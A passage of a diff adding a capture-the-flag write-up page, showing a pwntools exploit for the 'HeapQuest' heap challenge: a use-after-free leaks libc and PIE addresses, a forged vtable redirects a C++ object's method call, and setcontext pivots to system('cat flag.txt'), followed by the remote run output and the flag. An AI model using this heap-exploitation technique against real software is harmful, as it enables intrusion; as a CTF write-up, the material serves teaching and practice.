+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Contents: &#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">data</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="n">size</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">))</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Chest filled.</span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">target</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="k">else</span> <span class="s1">&#39;local&#39;</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="n">start</span><span class="p">(</span><span class="n">target</span><span class="p">)</span>
+    <span class="n">SIZE</span> <span class="o">=</span> <span class="mh">0x410</span>
+
+    <span class="c1"># 1) Chest 0 = cible, chest 1 = garde-fou (empêche la fusion avec le top).</span>
+    <span class="n">new_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="n">SIZE</span><span class="p">)</span>
+    <span class="n">new_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="n">SIZE</span><span class="p">)</span>
+
+    <span class="c1"># 2) Appraise copie le Chest par valeur et libère items -&gt; UAF, chunk unsorted.</span>
+    <span class="n">appraise</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>
+
+    <span class="c1"># 3) Fuite libc depuis le unsorted bin.</span>
+    <span class="n">leak</span> <span class="o">=</span> <span class="n">open_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="n">SIZE</span><span class="p">)</span>
+    <span class="n">libc_base</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">leak</span><span class="p">[</span><span class="mi">0</span><span class="p">:</span><span class="mi">8</span><span class="p">])</span> <span class="o">-</span> <span class="n">UNSORTED_OFF</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;libc leak = </span><span class="si">{</span><span class="n">u64</span><span class="p">(</span><span class="n">leak</span><span class="p">[</span><span class="mi">0</span><span class="p">:</span><span class="mi">8</span><span class="p">])</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1"> -&gt; libc_base = </span><span class="si">{</span><span class="n">libc_base</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+
+    <span class="c1"># 4) Le héros (new Warrior) réutilise le début du chunk libéré de chest 0.</span>
+    <span class="n">recruit</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;AAAA&#39;</span><span class="p">)</span>
+
+    <span class="c1"># 5) Le contenu du héros est lisible via chest 0 : vptr (PIE) + ptr SSO (heap).</span>
+    <span class="n">leak2</span> <span class="o">=</span> <span class="n">open_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="n">SIZE</span><span class="p">)</span>
+    <span class="n">vptr</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">leak2</span><span class="p">[</span><span class="mh">0x00</span><span class="p">:</span><span class="mh">0x08</span><span class="p">])</span>
+    <span class="n">sso_ptr</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">leak2</span><span class="p">[</span><span class="mh">0x08</span><span class="p">:</span><span class="mh">0x10</span><span class="p">])</span>
+    <span class="n">pie_base</span> <span class="o">=</span> <span class="n">vptr</span> <span class="o">-</span> <span class="n">WARRIOR_VT_OFF</span>
+    <span class="n">hero</span> <span class="o">=</span> <span class="n">sso_ptr</span> <span class="o">-</span> <span class="mh">0x18</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;vptr=</span><span class="si">{</span><span class="n">vptr</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1"> pie_base=</span><span class="si">{</span><span class="n">pie_base</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1"> sso_ptr=</span><span class="si">{</span><span class="n">sso_ptr</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1"> hero=</span><span class="si">{</span><span class="n">hero</span><span class="si">:</span><span class="s1">#x</span><span class="si">}</span><span class="s1">&#39;</span><span class="p">)</span>
+    <span class="k">assert</span> <span class="n">leak2</span><span class="p">[</span><span class="mh">0x40</span><span class="p">:</span><span class="mh">0x48</span><span class="p">]</span> <span class="o">==</span> <span class="n">p64</span><span class="p">(</span><span class="n">hero</span><span class="p">),</span> <span class="s1">&#39;party-&gt;members[0] inattendu&#39;</span>
+
+    <span class="c1"># 6) ucontext + faux vtable dans le chunk du héros.</span>
+    <span class="n">VTABLE</span> <span class="o">=</span> <span class="mh">0x300</span>
+    <span class="n">FPSTATE</span> <span class="o">=</span> <span class="mh">0x180</span>
+    <span class="n">STACK</span> <span class="o">=</span> <span class="mh">0x288</span>   <span class="c1"># 0x288 % 16 == 8 : alignement ABI attendu à l&#39;entrée de system()</span>
+    <span class="n">CMD</span> <span class="o">=</span> <span class="mh">0x380</span>
+
+    <span class="n">payload</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="n">SIZE</span><span class="p">)</span>
+    <span class="k">def</span><span class="w"> </span><span class="nf">q</span><span class="p">(</span><span class="n">off</span><span class="p">,</span> <span class="n">val</span><span class="p">):</span>
+        <span class="n">payload</span><span class="p">[</span><span class="n">off</span><span class="p">:</span><span class="n">off</span><span class="o">+</span><span class="mi">8</span><span class="p">]</span> <span class="o">=</span> <span class="n">p64</span><span class="p">(</span><span class="n">val</span><span class="p">)</span>
+
+    <span class="n">q</span><span class="p">(</span><span class="mh">0x00</span><span class="p">,</span> <span class="n">hero</span> <span class="o">+</span> <span class="n">VTABLE</span><span class="p">)</span>           <span class="c1"># vptr -&gt; faux vtable</span>
+    <span class="n">q</span><span class="p">(</span><span class="mh">0x40</span><span class="p">,</span> <span class="n">hero</span><span class="p">)</span>                    <span class="c1"># party-&gt;members[0], à préserver (offset 0x40)</span>
+    <span class="n">q</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="n">hero</span> <span class="o">+</span> <span class="n">CMD</span><span class="p">)</span>              <span class="c1"># ucontext: rdi = &quot;cat flag.txt&quot;</span>
+    <span class="n">q</span><span class="p">(</span><span class="mh">0xa0</span><span class="p">,</span> <span class="n">hero</span> <span class="o">+</span> <span class="n">STACK</span><span class="p">)</span>            <span class="c1"># ucontext: rsp</span>
+    <span class="n">q</span><span class="p">(</span><span class="mh">0xa8</span><span class="p">,</span> <span class="n">libc_base</span> <span class="o">+</span> <span class="n">SYSTEM_OFF</span><span class="p">)</span>  <span class="c1"># ucontext: rip = system</span>
+    <span class="n">q</span><span class="p">(</span><span class="mh">0xe0</span><span class="p">,</span> <span class="n">hero</span> <span class="o">+</span> <span class="n">FPSTATE</span><span class="p">)</span>          <span class="c1"># ucontext: fpstate lisible</span>
+    <span class="n">payload</span><span class="p">[</span><span class="mh">0x1c0</span><span class="p">:</span><span class="mh">0x1c4</span><span class="p">]</span> <span class="o">=</span> <span class="n">p32</span><span class="p">(</span><span class="mh">0x1f80</span><span class="p">)</span>  <span class="c1"># ucontext: mxcsr valide</span>
+    <span class="n">q</span><span class="p">(</span><span class="n">STACK</span><span class="p">,</span> <span class="n">libc_base</span> <span class="o">+</span> <span class="n">EXIT_OFF</span><span class="p">)</span>   <span class="c1"># retour de system -&gt; _exit</span>
+    <span class="n">q</span><span class="p">(</span><span class="n">VTABLE</span><span class="p">,</span> <span class="n">libc_base</span> <span class="o">+</span> <span class="n">SETCONTEXT_OFF</span><span class="p">)</span>
+    <span class="n">payload</span><span class="p">[</span><span class="n">CMD</span><span class="p">:</span><span class="n">CMD</span><span class="o">+</span><span class="nb">len</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;cat flag.txt</span><span class="se">\x00</span><span class="s1">&#39;</span><span class="p">)]</span> <span class="o">=</span> <span class="sa">b</span><span class="s1">&#39;cat flag.txt</span><span class="se">\x00</span><span class="s1">&#39;</span>
+
+    <span class="c1"># 7) Écraser l&#39;objet Hero par l&#39;UAF puis déclencher attack().</span>
+    <span class="n">fill_chest</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="nb">bytes</span><span class="p">(</span><span class="n">payload</span><span class="p">),</span> <span class="n">SIZE</span><span class="p">)</span>
+    <span class="n">wait_menu</span><span class="p">(</span><span class="n">p</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;4&#39;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Hero index: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;0&#39;</span><span class="p">)</span>
+
+    <span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">5</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="n">out</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s1">&#39;replace&#39;</span><span class="p">))</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s1">&#39;__main__&#39;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<p>After testing locally, we run the same script against the remote service:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py pwn-heapquest.challenges.bsides.shellmates.club:11406
+[+] Opening connection to pwn-heapquest... on port 11406: Done
+[*] libc leak = 0x7f09f8c4ab20 -&gt; libc_base = 0x7f09f8a46000
+[*] vptr=0x55e4aee3ec18 pie_base=0x55e4aee39000 sso_ptr=0x55e4aee522e8 hero=0x55e4aee522d0
+shellmates{l4rg3b1n_gr3w_th3_p4rty_0n_4_h34p_qu3st}</code></pre></div>
+<p>The flag comes out right after <code>attack()</code>: <code>setcontext</code> pivoted to <code>system("cat flag.txt")</code>, then <code>_exit</code> closed the process without leaving any error trail.</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{l4rg3b1n_gr3w_th3_p4rty_0n_4_h34p_qu3st}</code></pre></div>
       </div>
 
